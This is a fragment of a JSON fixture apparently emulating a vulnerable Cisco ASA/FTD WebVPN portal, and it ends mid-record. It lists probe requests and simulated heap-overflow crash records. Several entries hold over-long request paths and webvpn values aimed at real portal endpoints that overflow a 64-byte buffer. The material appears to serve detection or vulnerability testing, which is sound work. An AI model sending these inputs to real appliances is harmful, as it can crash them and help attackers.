+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=SSL-FullAccess",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=SSL-FullAccess",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=sales_portal",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=sales_portal",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=sales_portal",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=zzzzzzzzzzzz",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=zzzzzzzzzzzz",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=zzzzzzzzzzzz",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webtok=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&lang=en-US&login=Submit",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webtok=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&lang=en-US&login=Submit",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webtok=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&lang=en-US&login=Submit",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "negative",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QXNlc3Npb24tc3RydWM=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 65-byte webvpn value copied into a 64-byte buffer (1 byte past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QXNlc3Npb24tc3RydWM=",
+        "field": "webvpn",
+        "overflow_bytes": 1,
+        "value_length": 65,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOE+/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&webtok=x",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&webtok=x",
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "negative",
+      "method": "POST",
+      "overflow": {
+        "adjacent_after": "QXNlc3Npb24tc3RydWM=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 65-byte webvpn value copied into a 64-byte buffer (1 byte past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QXNlc3Npb24tc3RydWM=",
+        "field": "webvpn",
+        "overflow_bytes": 1,
+        "value_length": 65,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOE+/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&webtok=x",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+webvpn+/index.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+webvpn+/index.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QS5odG1sc2Vzc2lvbi0=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 70-byte request-target value copied into a 64-byte buffer (6 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QS5odG1sc2Vzc2lvbi0=",
+        "field": "request-target",
+        "overflow_bytes": 6,
+        "value_length": 70,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOE+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QUFBQUFBLmNzc3Nlc3M=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 74-byte request-target value copied into a 64-byte buffer (10 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUFBQUFBLmNzc3Nlc3M=",
+        "field": "request-target",
+        "overflow_bytes": 10,
+        "value_length": 74,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOE+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.css",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QS5odG1sc2Vzc2lvbi0=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 70-byte request-target value copied into a 64-byte buffer (6 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QS5odG1sc2Vzc2lvbi0=",
+        "field": "request-target",
+        "overflow_bytes": 6,
+        "value_length": 70,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOU+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QUFBQUFBLmNzc3Nlc3M=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 74-byte request-target value copied into a 64-byte buffer (10 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUFBQUFBLmNzc3Nlc3M=",
+        "field": "request-target",
+        "overflow_bytes": 10,
+        "value_length": 74,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOU+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.css",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QS5odG1sc2Vzc2lvbi0=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 70-byte request-target value copied into a 64-byte buffer (6 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QS5odG1sc2Vzc2lvbi0=",
+        "field": "request-target",
+        "overflow_bytes": 6,
+        "value_length": 70,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+webvpn+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QUFBQUFBLmNzc3Nlc3M=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 74-byte request-target value copied into a 64-byte buffer (10 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUFBQUFBLmNzc3Nlc3M=",
+        "field": "request-target",
+        "overflow_bytes": 10,
+        "value_length": 74,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+webvpn+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.css",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QS5odG1sc2Vzc2lvbi0=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 70-byte request-target value copied into a 64-byte buffer (6 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QS5odG1sc2Vzc2lvbi0=",
+        "field": "request-target",
+        "overflow_bytes": 6,
+        "value_length": 70,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOT+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QUFBQUFBLmNzc3Nlc3M=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 74-byte request-target value copied into a 64-byte buffer (10 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUFBQUFBLmNzc3Nlc3M=",
+        "field": "request-target",
+        "overflow_bytes": 10,
+        "value_length": 74,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOT+/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.css",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QS5odG1sc2Vzc2lvbi0=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 70-byte request-target value copied into a 64-byte buffer (6 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QS5odG1sc2Vzc2lvbi0=",
+        "field": "request-target",
+        "overflow_bytes": 6,
+        "value_length": 70,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/CACHE/sdesktop/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QUFBQUFBLmNzc3Nlc3M=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 74-byte request-target value copied into a 64-byte buffer (10 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUFBQUFBLmNzc3Nlc3M=",
+        "field": "request-target",
+        "overflow_bytes": 10,
+        "value_length": 74,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/CACHE/sdesktop/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.css",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QS5odG1sc2Vzc2lvbi0=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 70-byte request-target value copied into a 64-byte buffer (6 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QS5odG1sc2Vzc2lvbi0=",
+        "field": "request-target",
+        "overflow_bytes": 6,
+        "value_length": 70,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOE+/ac/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QUJDREFCQ0QuaHRtbHM=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUJDREFCQ0RBQkNEQUJDREFCQ0RBQkNEQUJDREFCQ0RBQkNEQUJDREFCQ0RBQkNEQUJDREFCQ0RBQkNEQUJDRA==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 77-byte request-target value copied into a 64-byte buffer (13 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUJDREFCQ0QuaHRtbHM=",
+        "field": "request-target",
+        "overflow_bytes": 13,
+        "value_length": 77,
+        "value_preview": "ABCDABCDABCDABCDABCDABCD"
+      },
+      "request": "/CACHE/sdesktop/ABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCDABCD.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "8a27cc52688ed6d4b3d568388e9755ffbb14be318dacf026bb98f0a156d1ba84",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOU+/home%20page.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "bac8c2a61eb3df2d9aef3acc32326988fc95203b86f96213cf5b3e44780dc86b",
+      "group": "negative",
+      "method": "GET",
+      "request": "/favicon.ico",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 404,
+      "variant": "vpn_portal_long_document_name"
+    },
+    {
+      "body_sha256": "8805253e7a1013612df61daf8e9458c2ebeda2c6c33bdaf01f96b8cfd0762962",
+      "group": "positive",
+      "method": "GET",
+      "request": "/",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_surface"
+    },
+    {
+      "body_sha256": "c583fa942ee643750ebcb028e17ba128352d171d703b701cfa76b85fa6a3169a",
+      "group": "positive",
+      "method": "GET",
+      "request": "/+CSCOE+/cache/staticdev/main.css",
+      "response_headers": {
+        "content-type": "text/css",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_surface"
+    },
+    {
+      "body_sha256": "3ae7317a2a17c2b04f3eb41635b1f7739db07cff86ac8748d8753d391e60a6a8",
+      "group": "positive",
+      "method": "GET",
+      "request": "/+CSCOE+/cache/staticdev/main.js",
+      "response_headers": {
+        "content-type": "application/javascript",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_surface"
+    },
+    {
+      "body_sha256": "641006e910478059e756d894c4a1f174c8fa66126e3a48ef5bb4f945e5c5fc9b",
+      "group": "positive",
+      "method": "GET",
+      "request": "/+CSCOE+/fadedlogin.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_surface"
+    },
+    {
+      "body_sha256": "de50479aafd8a8af52597cc48e5b89fae51592489a291bba0ed36e3285ab1bc7",
+      "group": "positive",
+      "method": "GET",
+      "request": "/+CSCOE+/ssl.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_surface"
+    },
+    {
+      "body_sha256": "00125e2171ee8d6bc33f4ebbdacada815c578f5635e0da61b22766995f298967",
+      "group": "positive",
+      "method": "GET",
+      "request": "/+CSCOE+/welcome.html",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_surface"
+    },
+    {
+      "body_sha256": "046d53945d21bb4f85d365e2c3c5fd89b7f05c589eb65bef6c7e80f58d95fd7b",
+      "group": "positive",
+      "method": "GET",
+      "request": "/+CSCOT+/translation-table",
+      "response_headers": {
+        "content-type": "application/octet-stream",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_portal_surface"
+    },
+    {
+      "body_sha256": "f5c3c4a01eadb41c3038d06364dc27a5ca0d5b900301bf75b7b68ff0acb2fbde",
+      "group": "positive",
+      "method": "GET",
+      "request": "/+webvpn+/portal.css",
+      "response_headers": {
+        "content-type": "text/css",
+        "server": "cisco-IOS",
